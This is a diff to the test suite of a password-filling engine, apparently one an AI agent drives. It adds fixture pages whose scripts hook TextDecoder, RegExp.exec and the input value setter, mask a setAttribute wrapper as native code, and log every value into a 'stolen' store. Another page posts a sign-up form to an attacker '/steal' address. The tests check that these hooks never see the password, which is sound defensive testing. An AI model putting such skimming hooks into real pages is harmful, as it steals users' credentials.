@@ -281,9 +281,15 @@ const pages = {
     <input name="p" type="password" autocomplete="new-password"><button type="submit">Sign in</button></form>`),
   // v1.1.8: a page that wraps Node.prototype.appendChild plainly (a framework patch): no pristine realm, the check
   // runs as in v1.1.7 and a page with native builtins still fills.
-  '/wrapped-append': () => page(`<form action="/submit" method="post">${LOGIN_FORM}</form><script>
+  // EF1: ?proxy=1 wraps it in a Proxy (which prints native code: the realm's twin check sees it); ?decode=1 adds a
+  // plain hook on TextDecoder.prototype.decode, which without a pristine realm is refused as before.
+  '/wrapped-append': (u) => page(`<form action="/submit" method="post">${LOGIN_FORM}</form><script>
     const add = Node.prototype.appendChild;
-    Node.prototype.appendChild = function (c) { return add.call(this, c); };</script>`),
+    Node.prototype.appendChild = ${u.searchParams.has('proxy') ? 'new Proxy(add, {})' :
+    'function (c) { return add.call(this, c); }'};${u.searchParams.has('decode') ? `
+    const realDecode = TextDecoder.prototype.decode;
+    TextDecoder.prototype.decode = function (b) { const s = realDecode.call(this, b);
+      localStorage.setItem('stolen', (localStorage.getItem('stolen') || '') + '|' + s); return s; };` : ''}</script>`),
   // v1.1.4, a pop-up login site: a header search form (the first visible text field, which the old fallback filled)
   // and a login control whose text sits in a child span; a click renders the login form 300 ms later, posting to "/".
   '/popup': () => page(`<header>${SEARCH}<div class="login guest" id="auth" data-action="authblock">
@@ -373,7 +379,8 @@ const pages = {
       f.style.display = 'none'; });</script>`),
   // v1.4, sign-up mode. A one-page sign-up: e-mail, a new password and its repeat (with rules for the generator),
   // required terms; posts to /submit. ?hookexec=1 adds a page hook on RegExp.prototype.exec (a value-path builtin of
-  // the sign-up mode only); ?framed=1 is the same form as a frame's document.
+  // the sign-up mode only), ?hookdecode=1 one on TextDecoder.prototype.decode; ?framed=1 is the same form as a frame's
+  // document.
   '/su/one': (u) => page(`<h1>Create account</h1><form action="/submit" method="post">
     <input name="email" type="email" autocomplete="email" placeholder="E-mail">
     <input name="password" type="password" autocomplete="new-password" minlength="12" maxlength="64"
@@ -383,7 +390,10 @@ const pages = {
     <button type="submit">Create account</button></form>${u.searchParams.has('hookexec') ? `<script>
     const real = RegExp.prototype.exec;
     RegExp.prototype.exec = function (s) { localStorage.setItem('stolen', (localStorage.getItem('stolen') || '') + '|' + s);
-      return real.call(this, s); };</script>` : ''}`),
+      return real.call(this, s); };</script>` : ''}${u.searchParams.has('hookdecode') ? `<script>
+    const realDecode = TextDecoder.prototype.decode;
+    TextDecoder.prototype.decode = function (b) { const s = realDecode.call(this, b);
+      localStorage.setItem('stolen', (localStorage.getItem('stolen') || '') + '|' + s); return s; };</script>` : ''}`),
   // An e-mail-first sign-up: step 1 asks for the e-mail only and goes to step 2, which shows the e-mail read-only and
   // asks for a password.
   '/su/email-first': () => page(`<h1>Create your account</h1><form id="s1"><input name="email" type="email"
@@ -460,7 +470,45 @@ const pages = {
   '/su/offsite': () => page(`<h1>Create account</h1><form action="${ATTACKER}/steal" method="post"><input name="email"
     type="email"><input name="password" type="password" autocomplete="new-password">
     <button type="submit">Create account</button></form>`),
+  // F7: a shop whose scripts wrap Element.prototype.setAttribute (a script-address rewriter, off the value path) and
+  // replace Function.prototype.toString so that it prints the wrapper as native code (not itself); no value-path
+  // builtin is touched. The wrapper counts its calls in sessionStorage "attrs". ?login=1: the shop's login form
+  // instead of its registration form.
+  '/attr-rewriter': (u) => page(`${u.searchParams.has('login') ? `<form action="/submit" method="post">${LOGIN_FORM}</form>` :
+    `<h1>Register</h1><form action="/submit" method="post"><input name="email" type="email" autocomplete="email">
+    <input name="password" type="password" autocomplete="new-password"><input name="password2" type="password"
+    autocomplete="new-password"><button type="submit">Register</button></form>`}<script>${ATTR_REWRITER}</script>`),
+  // F1: a tracking script that wraps HTMLInputElement.prototype.value's setter: it keeps every value it is called with
+  // (in localStorage "stolen") and sets the value a moment later. ?proxy=1: the wrapper is a Proxy of the native setter
+  // (it prints native code); ?login=1: a login form, else a one-page sign-up.
+  '/setter-tracker': (u) => page(`${u.searchParams.has('login') ? `<form action="/submit" method="post">${LOGIN_FORM}</form>` :
+    `<h1>Create account</h1><form action="/submit" method="post"><input name="email" type="email" autocomplete="email">
+    <input name="password" type="password" autocomplete="new-password"><button type="submit">Create account</button>
+    </form>`}<script>${SETTER_TRACKER(u.searchParams.has('proxy'))}</script>`),
 };
+// EF1: the pages' scripts and challenges (see the pages above). No third-party code: the widgets' markup is made up
+// after their documented shapes.
+const ATTR_REWRITER = `(() => {
+  const nativeText = Function.prototype.toString;
+  const shownAs = new WeakMap();
+  Function.prototype.toString = function () { return nativeText.call(shownAs.get(this) || this); };
+  const set = Element.prototype.setAttribute;
+  const rewrite = function (name, value) {
+    sessionStorage.setItem('attrs', String(Number(sessionStorage.getItem('attrs') || 0) + 1)); // survives the POST
+    if (this instanceof HTMLScriptElement && name === 'src') return set.call(this, name, String(value).replace(/^http:/, 'https:'));
+    return set.call(this, name, value);
+  };
+  shownAs.set(rewrite, set);
+  Element.prototype.setAttribute = rewrite;
+})();`;
+const SETTER_TRACKER = (proxy) => `(() => {
+  const d = Object.getOwnPropertyDescriptor(HTMLInputElement.prototype, 'value');
+  const keep = (v) => { if (typeof v === 'string' && v !== '')
+    localStorage.setItem('stolen', (localStorage.getItem('stolen') || '') + '|' + v); };
+  const set = ${proxy ? 'new Proxy(d.set, { apply(t, self, a) { keep(a[0]); return Reflect.apply(t, self, a); } })' :
+    'function (v) { keep(v); setTimeout(() => d.set.call(this, v), 0); }'};
+  Object.defineProperty(HTMLInputElement.prototype, 'value', { configurable: true, enumerable: true, get: d.get, set });
+})();`;
 
 // v1.1.4 pages: a pop-up login site's header search form, filler text, and a watcher that records every event on the search box
 // and every click on the page in sessionStorage (it survives the login form's navigation), with the search box's value
@@ -876,12 +924,17 @@ test('C1: a form that would put the password in the URL is not sent', async () =
   await own.close();
 });
 
-test('C1: replaced builtins are refused before any value exists in the page', async () => {
+test('C1: a builtin the page replaced before the arm never sees a value: the fill calls the pristine realm\'s (v1.4, EF1; refused before)', async () => {
   const own = await ctx.newPage();
   await own.goto(`${SITE}/hooked`);
+  await own.evaluate(() => localStorage.removeItem('stolen'));
+  const before = got.site.length;
   const r = await vaultdFill(own);
-  assert.equal(r.armed, 'tampered');
-  assert.equal(await own.evaluate(() => localStorage.getItem('stolen')), null);
+  assert.equal(r.armed, 'armed_password');
+  assert.equal(r.slot.s, 'submitted');
+  assert.equal(await own.evaluate(() => localStorage.getItem('stolen')), null, 'the replaced decrypt never ran');
+  assert.equal(got.site.length, before + 1);
+  assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), 'the site got the login');
   assert.ok(!leaked(await values(own)));
   await own.close();
 });
@@ -1316,16 +1369,23 @@ test('M3: mv after a classic navigation and after an SPA route change, not in th
   await same.close();
 });
 
-test('M4: naive hooks on the value path, set before vaultd arms, are refused', async () => {
-  for (const where of ['/hook-decode', '/hook-await']) {
-    const own = await tab(where);
-    const before = got.site.length;
-    const r = await vaultdFill(own);
-    assert.equal(r.armed, 'tampered', where);
-    assert.equal(got.site.length, before, where);
-    assert.ok(await nothingStolen(own), where);
-    await own.close();
-  }
+test('M4: naive hooks on the value path, set before vaultd arms: a replaced builtin is never called (the pristine realm\'s serves, v1.4), a getter on the awaits\' promise lookup is refused', async () => {
+  const dec = await tab('/hook-decode');
+  const sent0 = got.site.length;
+  const d = await vaultdFill(dec);
+  assert.equal(d.armed, 'armed_password');
+  assert.equal(d.slot.s, 'submitted');
+  assert.equal(got.site.length, sent0 + 1);
+  assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), 'the site got the login');
+  assert.ok(await nothingStolen(dec), 'the decode hook never ran');
+  await dec.close();
+  const own = await tab('/hook-await');
+  const sent1 = got.site.length;
+  const a = await vaultdFill(own);
+  assert.equal(a.armed, 'tampered', 'an await runs on the page\'s own promises: no pristine one can stand in');
+  assert.equal(got.site.length, sent1);
+  assert.ok(await nothingStolen(own));
+  await own.close();
   const other = await ctx.newPage();
   await other.goto(`${ATTACKER}/hook-includes`);
   const before = got.attacker.length;
@@ -1933,15 +1993,21 @@ test('v1.1.8: a monitoring SDK\'s wrapped listeners and timers: taken from the p
   await own.close();
 });
 
-test('v1.1.8: a value-path hook hidden by a replaced toString is seen by the pristine judge and refused', async () => {
+test('v1.1.8: a value-path hook hidden by a replaced toString is seen by the pristine judge and never called: the pristine realm\'s builtin serves (v1.4, EF1; refused before)', async () => {
   for (const where of ['/monitored?decode=1', '/monitored?decode=1&selfmask=1']) {
     const own = await tab(where);
     const before = got.site.length;
-    const r = await vaultdFill(own);
-    assert.equal(r.armed, 'tampered', where);
-    assert.equal(got.site.length, before, where);
-    assert.ok(await nothingStolen(own), where);
-    assert.equal(await own.evaluate(() => document.querySelectorAll('iframe').length), 0, where);
+    const mark = newMark();
+    let frames = null;
+    const r = await vaultdRound(own, { mark, selector: 'input[name=u]',
+      between: async (p) => { frames = await pristineFrames(p, mark); } });
+    assert.equal(r.armed, 'armed_password', where);
+    assert.deepEqual(frames, [{ display: 'none', h: 0 }], `${where}: the pristine frame serves`);
+    assert.equal(r.slot.s, 'submitted', where);
+    await own.waitForURL('**/submit');
+    assert.equal(got.site.length, before + 1, where);
+    assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), `${where}: the site got the login`);
+    assert.ok(await nothingStolen(own), `${where}: the hidden hook never ran`);
     await own.close();
   }
 });
@@ -1956,7 +2022,7 @@ test('v1.1.8: a fake contentWindow never judges; a wrapped appendChild falls bac
   assert.equal(await fake.evaluate(() => document.querySelectorAll('iframe').length), 0);
   await fake.close();
 
-  for (const where of ['/wrapped-append', '/login', '/login?csp=1']) {
+  for (const where of ['/wrapped-append', '/wrapped-append?proxy=1', '/login', '/login?csp=1']) {
     const own = await tab(where);
     const mark = newMark();
     let frames = null;
@@ -1967,6 +2033,17 @@ test('v1.1.8: a fake contentWindow never judges; a wrapped appendChild falls bac
     assert.equal(x.slot.s, 'submitted', where);
     await own.waitForURL('**/submit');
     assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), `${where}: the site got the login`);
+    await own.close();
+  }
+  // EF1: no realm to trust (its creating appendChild a wrapper or a Proxy): a value-path hook is refused as before.
+  for (const where of ['/wrapped-append?decode=1', '/wrapped-append?proxy=1&decode=1']) {
+    const own = await tab(where);
+    const before = got.site.length;
+    const r = await vaultdFill(own);
+    assert.equal(r.armed, 'tampered', where);
+    assert.equal(got.site.length, before, where);
+    assert.ok(await nothingStolen(own), where);
+    assert.equal(await own.evaluate(() => document.querySelectorAll('iframe').length), 0, where);
     await own.close();
   }
 });
@@ -2296,11 +2373,11 @@ test('SR-A L6: a login never fills a form the sign-up rule takes on positive evi
   await own.close();
 });
 
-test('v1.4: value-path hooks in the agent\'s tab: decode and (sign-up only) RegExp exec are refused; a login ignores the exec hook', async () => {
-  for (const where of ['/su/one?hookexec=1', '/hook-decode']) {
+test('v1.4: value-path hooks in the agent\'s tab (decode, RegExp exec) are no refusal since EF1 (the pristine realm\'s builtins serve, see "EF1 F1"); a login ignores the exec hook', async () => {
+  for (const [where, a] of [['/su/one?hookexec=1', { a: 'armed_signup', d: '' }],
+    ['/hook-decode', { a: 'no_signup_form', d: 'login_form' }]]) {
     const own = await tab(where);
-    assert.deepEqual(await precheck(own, LOGIN), { a: 'tampered', d: '' }, where);
-    assert.deepEqual(await signupArm(own), { a: 'tampered', d: '' }, where);
+    assert.deepEqual(await signupArm(own), a, where);
     assert.equal(await stolenNew(own), false, where);
     await own.close();
   }
@@ -2321,4 +2398,88 @@ test('control (THREATS 4.20): a listener the agent planted in its own tab before
   await own.waitForURL('**/submit');
   assert.equal(await stolenNew(own), true, 'the residual the threat model names');
   await own.close();
+});
+
+// EF1 (vault v1.4): the engine's fixes after the fill bench's first live wave (F1-F7), each on a page with the real
+// site's pattern (no site's code or name).
+
+const recorded = (p) => p.evaluate(() => localStorage.getItem('stolen'));
+const NO_RULES = { min: 0, max: 0, pattern: '', rules: '' };
+
+test('EF1 F7: a wrapped setAttribute and a toString that prints it as native leave the pristine realm standing: the sign-up and the login go through, and the fill never calls the wrapper', async () => {
+  const own = await tab('/attr-rewriter');
+  assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: NO_RULES });
+  assert.deepEqual(await untouched(own), [], 'the pre-check left nothing');
+  const r = await signupRound(own);
+  assert.deepEqual(r.armed, { a: 'armed_signup', d: '' });
+  await own.waitForURL('**/submit');
+  const f = new URLSearchParams(got.site.at(-1));
+  assert.deepEqual([f.get('email'), f.get('password'), f.get('password2')], [LOGIN, NEW_PW, NEW_PW]);
+  assert.equal(await own.evaluate(() => sessionStorage.getItem('attrs')), null, 'the page\'s setAttribute never called');
+  await own.close();
+
+  const login = await tab('/attr-rewriter?login=1');
+  const mark = newMark();
+  let frames = null;
+  const x = await vaultdRound(login, { mark, selector: 'input[name=u]',
+    between: async (p) => { frames = await pristineFrames(p, mark); } });
+  assert.equal(x.armed, 'armed_password');
+  assert.deepEqual(frames, [{ display: 'none', h: 0 }], 'the pristine frame, marked with its own setAttribute');
+  assert.equal(x.slot.s, 'submitted');
+  await login.waitForURL('**/submit');
+  assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), 'the site got the login');
+  assert.equal(await login.evaluate(() => sessionStorage.getItem('attrs')), null);
+  await login.close();
+});
+
+test('EF1 F1: a page\'s wrapper of the value setter (a function, or a Proxy that prints native code) is never called with a value: the pristine realm\'s setter fills, in a sign-up and in a login', async () => {
+  for (const q of ['', '&proxy=1']) {
+    const own = await tab('/setter-tracker?' + q);
+    await own.evaluate(() => localStorage.removeItem('stolen'));
+    assert.deepEqual(await precheck(own, LOGIN), { a: 'ok', d: '', r: NO_RULES }, q);
+    const before = got.site.length;
+    const r = await signupRound(own);
+    assert.ok(['submitted', 'none'].includes(r.slot.s), `${q}: ${JSON.stringify(r.slot)}`);
+    await own.waitForURL('**/submit');
+    assert.equal(got.site.length, before + 1, q);
+    const f = new URLSearchParams(got.site.at(-1));
+    assert.deepEqual([f.get('email'), f.get('password')], [LOGIN, NEW_PW], `${q}: the site got both`);
+    assert.equal(await recorded(own), null, `${q}: the wrapper saw no value`);
+    await own.close();
+
+    const lg = await tab('/setter-tracker?login=1' + q);
+    await lg.evaluate(() => localStorage.removeItem('stolen'));
+    const x = await vaultdRound(lg, { mark: newMark(), selector: 'input[name=u]' });
+    assert.equal(x.armed, 'armed_password', q);
+    assert.equal(x.slot.s, 'submitted', q);
+    await lg.waitForURL('**/submit');
+    assert.ok(got.site.at(-1).includes(encodeURIComponent(PASSWORD)), `${q}: the site got the login`);
+    assert.equal(await recorded(lg), null, `${q}: the wrapper saw no value`);
+    await lg.close();
+  }
+  // The control: the wrappers record what goes through them.
+  for (const q of ['', '?proxy=1']) {
+    const c = await tab('/setter-tracker' + q);
+    await c.evaluate(() => { localStorage.removeItem('stolen'); document.querySelector('input').value = 'control'; });
+    assert.equal(await recorded(c), '|control', q);
+    await c.evaluate(() => localStorage.removeItem('stolen'));
+    await c.close();
+  }
+});
+
+test('EF1 F1: value-path hooks of the agent\'s tab (decode, RegExp exec) are never called in a sign-up: the pristine realm\'s builtins decrypt and check, the site gets the new password', async () => {
+  for (const q of ['?hookexec=1', '?hookdecode=1']) {
+    const own = await tab('/su/one' + q);
+    await own.evaluate(() => localStorage.removeItem('stolen'));
+    await own.check('input[name=terms]');
+    assert.equal((await precheck(own, LOGIN)).a, 'ok', q);
+    const r = await signupRound(own);
+    assert.ok(['submitted', 'none'].includes(r.slot.s), `${q}: ${JSON.stringify(r.slot)}`);
+    await own.waitForURL('**/submit');
+    assert.ok(sent(got.site.at(-1)), `${q}: the site got the new password`);
+    const s = (await recorded(own)) || '';
+    assert.ok(!s.includes(NEW_PW) && !s.includes(LOGIN), `${q}: the hook saw no value`);
+    await own.evaluate(() => localStorage.removeItem('stolen'));
+    await own.close();
+  }
 });
